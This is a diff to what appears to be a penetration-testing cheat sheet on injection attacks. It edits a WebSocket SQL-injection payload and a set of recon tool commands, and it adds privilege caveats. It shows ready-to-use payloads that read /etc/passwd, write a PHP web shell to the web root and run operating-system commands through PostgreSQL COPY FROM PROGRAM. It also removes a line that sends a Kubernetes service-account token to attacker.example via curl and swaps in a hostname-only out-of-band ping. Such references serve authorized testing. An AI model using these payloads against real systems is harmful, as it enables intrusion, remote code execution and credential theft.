@@ -91,7 +91,7 @@ id=1 AND '{"a":1}'::jsonb ? 'a'
 
 ```javascript
 const ws = new WebSocket("wss://target.com/api/search");
-ws.send('{"action":"search","query":"test\\\' OR 1=1--"}');
+ws.send(JSON.stringify({action: "search", query: "test' OR 1=1--"}));
 ```
 
 ### REST API Filter Injection
@@ -125,7 +125,7 @@ sqlmap -m sqli --dbs --batch
 ghauri -u "https://target.com/page?id=1" --dbs
 
 # Hidden parameter discovery
-hakrawler -url https://target.com | tee crawl
+echo https://target.com | hakrawler | tee crawl
 arjun -i crawl -oJ params.json
 ```
 
@@ -184,7 +184,7 @@ arjun -i crawl -oJ params.json
 -- File read
 ' UNION SELECT LOAD_FILE('/etc/passwd') --
 
--- Write web shell
+-- Write web shell (needs FILE privilege, secure_file_priv empty or pointing at the target dir -- it defaults to a restricted dir or NULL on modern installs -- and a web root writable by mysqld)
 ' UNION SELECT '<?php system($_GET["cmd"]); ?>' INTO OUTFILE '/var/www/html/shell.php' --
 
 -- Schema leak
@@ -211,13 +211,13 @@ arjun -i crawl -oJ params.json
 -- File read
 ' UNION SELECT pg_read_file('/etc/passwd',0,1000) --
 
--- OS command execution
+-- OS command execution (needs superuser or the pg_execute_server_program role)
 '; CREATE TABLE cmd_exec(cmd_output text);
   COPY cmd_exec FROM PROGRAM 'id';
   SELECT * FROM cmd_exec; --
 
--- K8s service account token exfil
-'; COPY (SELECT '') TO PROGRAM 'curl http://attacker.example/$(cat /var/run/secrets/kubernetes.io/serviceaccount/token)'; --
+-- Out-of-band proof (hostname only; don't exfiltrate tokens or secrets)
+'; COPY (SELECT '') TO PROGRAM 'curl http://<id>.oastify.com/$(hostname)'; --
 ```
 
 ### Oracle
@@ -243,7 +243,7 @@ username[$regex]=^adm&password[$regex]=^pass
 {"username": {"$in": ["admin"]}}
 ```
 
-### Neo4j / Cypher (CVE-2024-34517)
+### Neo4j / Cypher injection
 
 ```cypher
 -- Normal
